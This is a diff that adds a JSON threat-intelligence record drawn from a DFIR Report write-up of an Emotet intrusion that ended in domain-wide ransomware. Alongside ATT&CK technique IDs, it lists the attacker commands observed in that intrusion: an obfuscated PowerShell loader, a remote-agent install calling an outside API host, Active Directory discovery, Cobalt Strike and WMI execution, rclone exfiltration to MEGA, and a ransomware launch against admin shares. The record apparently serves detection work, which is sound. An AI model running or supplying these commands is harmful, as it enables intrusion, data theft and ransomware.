@@ -1,0 +1,239 @@
+{
+ "id": "2022-11-28-dfir-report-emotet-strikes-again-lnk-file-leads-to-domain-wide-ransomware",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Emotet Strikes Again - LNK File Leads to Domain Wide Ransomware",
+ "url": "https://thedfirreport.com/2022/11/28/emotet-strikes-again-lnk-file-leads-to-domain-wide-ransomware/",
+ "published": "2022-11-28",
+ "summary": "In June of 2022, we observed a threat actor gaining access to an environment via Emotet and operating over a eight day period. During this time period, multiple rounds of enumeration and lateral movement occurred using Cobalt Strike. Remote access tools were used for command and control, such as Tactical RMM and Anydesk. The threat […]",
+ "techniques": [
+  "T1059.001",
+  "T1055",
+  "T1070.004",
+  "T1570",
+  "T1078",
+  "T1569.002",
+  "T1021.002",
+  "T1018",
+  "T1057",
+  "T1218.011",
+  "T1218.010",
+  "T1087.002",
+  "T1069.002",
+  "T1082",
+  "T1486",
+  "T1135",
+  "T1039",
+  "T1071.001",
+  "T1219",
+  "T1567.002",
+  "T1021.001",
+  "T1204.002",
+  "T1566.001",
+  "T1210"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "..\\..\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -c \"&{'p8ArwZsj8ZO+Zy/dHPeI+siGhbaxtEhzwmd3zVObm9uG2CGKqz5m4AdzKWWzPmKrjJieG4O9';$BxQ='uYnIvc3RhdHMvUkppMnJRSTRRWHJXQ2ZnZG1pLyIsImh0dHBzOi8vd3d3LmVsYWJvcm8ucGwvaW1ncy9KWkgyR0lIdG9PNy8iLCJodHRwczovL2",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Initial Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /dclist:",
+   "program": "nltest.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Program Files\\TacticalAgent\\tacticalrmm.exe\" -m install --api https://api.floppasoftware.com --client-id 1 --site-id 1 --agent-type server --auth 5bc5f5263224697ff9a653f8efa7e7d7a2ce341920a03c60e4823331b2508c",
+   "program": "tacticalrmm.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\winlogon.exe",
+   "section": "Process Injection"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\RuntimeBroker.exe",
+   "section": "Process Injection"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\svchost.exe",
+   "section": "Process Injection"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\taskhostw.exe",
+   "section": "Process Injection"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\dllhost.exe",
+   "section": "Process Injection"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "whoami /groups",
+   "program": "whoami.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"domain computers\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group /domain \"Domain controllers\"",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"domain admins\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /trusted_domains",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group /domain \"Domain controller\"",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "find.exe -f \"objectcategory=computer\"",
+   "program": "find.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "find.exe -f \"(objectcategory=organizationalUnit)\"",
+   "program": "find.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "find.exe -subnets -f (objectCategory=subnet)",
+   "program": "find.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "find.exe -f \"(objectcategory=group)\"",
+   "program": "find.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "find.exe -gcb -sc trustdmp",
+   "program": "find.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "mstsc.exe /v:IP_ADDRESS_1",
+   "program": "mstsc.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "mstsc.exe /v:IP_ADDRESS_2",
+   "program": "mstsc.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\explorer.exe \"C:\\Windows\\SysWOW64\\explorer.exe\" \\\\IP_ADDRESS_1\\C$",
+   "program": "explorer.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\explorer.exe \"C:\\Windows\\SysWOW64\\explorer.exe\" \\\\IP_ADDRESS_2\\C$",
+   "program": "explorer.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\cmd.exe /c rundll32.exe C:\\ProgramData\\x86.dll, StartA",
+   "program": "cmd.exe",
+   "section": "Cobalt Strike Remote Service Creation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic /node:IP_Address process call create \"cmd.exe /c start C:\\Progradata\\sc_https_x64.exe\"",
+   "program": "wmic.exe",
+   "section": "WMI"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"MeshAgent.exe\" -b64exec cmVxdWlyZSgnd2luLWNvbnNvbGUnKS5oaWRlKCk7cmVxdWlyZSgnd2luLWRpc3BhdGNoZXInKS5jb25uZWN0KCczNzQ3Jyk7",
+   "program": "meshagent.exe",
+   "section": "AnyDesk"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rclone.exe copy \"\\\\SERVER.domain.name\\path\" mega:1 -q --ignore-existing --auto-confirm --multi-thread-streams 6 --transfers 6",
+   "program": "rclone.exe",
+   "section": "Exfiltration"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rclone.exe copy \"\\\\SERVER.domain.name\\path\" mega:2 -q --ignore-existing --auto-confirm --multi-thread-streams 6 --transfers 6",
+   "program": "rclone.exe",
+   "section": "Exfiltration"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32.exe locker.dll,run /TARGET=\\\\HOST1.DOMAIN.NAME\\C$ /TARGET=\\\\HOST2.DOMAIN.NAME\\C$ /TARGET=\\\\HOST3.DOMAIN.NAME\\C$ /login=DOMAIN\\Administrator /password=[REDACTED] /nolog /shareall",
+   "program": "rundll32.exe",
+   "truncated": true,
+   "section": "Ransomware"
+  }
+ ]
+}
